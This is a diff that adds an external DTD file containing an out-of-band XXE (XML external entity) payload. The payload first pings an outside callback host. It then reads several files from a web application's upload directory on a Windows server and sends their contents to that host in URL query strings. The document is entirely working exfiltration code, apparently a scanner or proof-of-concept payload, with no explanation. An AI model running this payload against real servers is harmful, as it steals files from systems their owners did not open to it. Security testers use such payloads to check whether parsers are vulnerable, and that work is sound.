@@ -1,0 +1,14 @@
+<!ENTITY % b SYSTEM "http://zai6.callback.red/i027-xxe-beacon-71b37229">
+%b;
+<!ENTITY % f1 SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/i027fc/i027fc1-71b37229.txt">
+<!ENTITY % e1 "<!ENTITY &#x25; x1 SYSTEM 'http://zai6.callback.red/i027-xxe-f1-71b37229?d=%f1;'>">
+%e1;
+%x1;
+<!ENTITY % f2 SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/i027fc/i027fc2-71b37229.txt">
+<!ENTITY % e2 "<!ENTITY &#x25; x2 SYSTEM 'http://zai6.callback.red/i027-xxe-f2-71b37229?d=%f2;'>">
+%e2;
+%x2;
+<!ENTITY % v1 SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/i027fv/i027fv1-71b37229.txt">
+<!ENTITY % ev1 "<!ENTITY &#x25; xv1 SYSTEM 'http://zai6.callback.red/i027-xxe-v1-71b37229?d=%v1;'>">
+%ev1;
+%xv1;
